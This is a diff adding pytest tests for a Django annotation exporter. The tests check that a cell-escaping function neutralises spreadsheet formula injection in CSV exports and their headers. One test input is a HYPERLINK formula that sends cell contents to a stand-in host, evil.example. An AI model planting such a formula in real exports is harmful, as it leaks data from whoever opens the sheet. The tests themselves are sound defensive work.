@@ -11,7 +11,9 @@ from django.contrib.contenttypes.models import ContentType
 from model_bakery import baker
 
 from activity.models import Activity
+from annotations.export import _csv_cell
 from annotations.models import Event, Label
+from annotations.vocabularies import register_vocabulary, unregister_vocabulary
 from epicurrents.models import AccessRight
 
 EXPORT_URL = "/annotations/api/v1/export"
@@ -1507,6 +1509,13 @@ class TestEnvelopeLabelling:
 class TestWithholdText:
     """``withhold_text=true``: the annotation-text rule applied to an export by choice."""
 
+    @pytest.fixture(autouse=True)
+    def kind_vocabulary(self):
+        """The scene's code is a term of a confined vocabulary; one nobody checks would be left out."""
+        register_vocabulary("epicurrents.test.kind", label="Kind", validator=lambda value, meta: None, confined=True)
+        yield
+        unregister_vocabulary("epicurrents.test.kind")
+
     @staticmethod
     def _scene(make_user):
         from annotations.models import Code
@@ -1637,3 +1646,94 @@ class TestWithholdText:
         assert body["metadata"]["restricted_to_own_annotations"] is True
         assert [row["object_hash"] for row in body["events"]] == [own.object_hash]
         assert client.get(f"{EXPORT_URL}?withhold_text=true&annotator_id={rater.pk}").status_code == 403
+
+
+class TestFormulaCells:
+    """2c-08: a name any reader of a recording may write must not run in the exporter's spreadsheet."""
+
+    @pytest.mark.parametrize(
+        ("value", "cell"),
+        [
+            ('=HYPERLINK("http://evil.example/?"&A1,"click")', '\'=HYPERLINK("http://evil.example/?"&A1,"click")'),
+            ("+SUM(A1)", "'+SUM(A1)"),
+            ("-2+3", "'-2+3"),
+            ("@SUM(A1)", "'@SUM(A1)"),
+            ("\t=1+1", "\t'=1+1"),
+            ("  =1+1", "  '=1+1"),
+            ("＝1+1", "'＝1+1"),
+            ("sharp wave;=1+1", "sharp wave;'=1+1"),
+            ("sharp wave\r\n=1+1", "sharp wave\r\n'=1+1"),
+            ('sharp wave;"=1+1;', "sharp wave;\"'=1+1;"),
+            ('sharp wave; " "=1+1;', 'sharp wave; " "\'=1+1;'),
+            ("-1e5+A1", "'-1e5+A1"),
+            ({"note": "a;=1+1"}, '{"note":"a;\'=1+1"}'),
+        ],
+    )
+    def test_a_formula_is_text(self, value, cell):
+        assert _csv_cell(value) == cell
+
+    @pytest.mark.parametrize(
+        "value",
+        [
+            "Fp1-F3",
+            "a=b",
+            '"=" sign',
+            "-70",
+            "+1.5",
+            "-1e5",
+            "-.5",
+            "-70,5",
+            "",
+            "left; right - both",
+            -70,
+            1.5,
+            [1, -2],
+        ],
+    )
+    def test_anything_else_is_unchanged(self, value):
+        assert _csv_cell(value) == ("[1,-2]" if value == [1, -2] else value)
+
+    def test_a_long_run_of_separators_is_quick(self):
+        assert len(_csv_cell("\n" * 1_000_000 + "=")) == 1_000_002
+
+    @pytest.mark.django_db
+    @pytest.mark.parametrize(
+        ("version_id", "line"),
+        [
+            ("x\n=1+1", "version_id=x =1+1"),
+            ("x\r\u2028=1+1", "version_id=x  =1+1"),
+            ("x;=1+1", "version_id=x;'=1+1"),
+            ("x,=1+1", "version_id=x,'=1+1"),
+            ('x, "=1+1"', "version_id=x, '=1+1'"),
+        ],
+    )
+    def test_a_filter_value_starts_no_cell_in_the_header(self, client, make_user, version_id, line):
+        """The value comes from the URL, and the exporter may be following somebody else's link."""
+        client.force_login(_staff(make_user))
+        text = client.get(EXPORT_URL, {"format": "csv", "types": "events", "version_id": version_id}).content.decode()
+        header = text[: text.index("author_id")].splitlines()
+        assert [entry for entry in header if entry.endswith(line)]
+        assert all(entry.startswith("#") for entry in header[:-1])
+
+    @pytest.mark.django_db
+    def test_a_quote_in_the_header_leaves_the_rows_quoting_alone(self, client, make_user):
+        """An open quote there would run on to the first quoted cell, and commas inside names would start cells."""
+        author = make_user()
+        client.force_login(_staff(make_user))
+        recording = _make_recording(author)
+        _make_event(author, recording, name="x,=1+1,")
+        query = {"format": "csv", "types": "events", "recording": [recording.content_hash, 'a,"']}
+        rows = list(csv.reader(io.StringIO(client.get(EXPORT_URL, query).content.decode())))
+        assert "x,=1+1," in rows[-1]
+        assert not [cell for row in rows for cell in row if cell.startswith("=")]
+
+    @pytest.mark.django_db
+    def test_the_export_says_so_and_json_keeps_the_name(self, client, make_user):
+        author = make_user()
+        client.force_login(_staff(make_user))
+        _make_event(author, _make_recording(author), name="=1+1")
+        text = client.get(f"{EXPORT_URL}?format=csv&types=events").content.decode()
+        assert ",'=1+1," in text
+        assert "# cells: text a spreadsheet would run" in text
+        body = _json_body(client.get(f"{EXPORT_URL}?types=events"))
+        assert [row["name"] for row in body["events"]] == ["=1+1"]
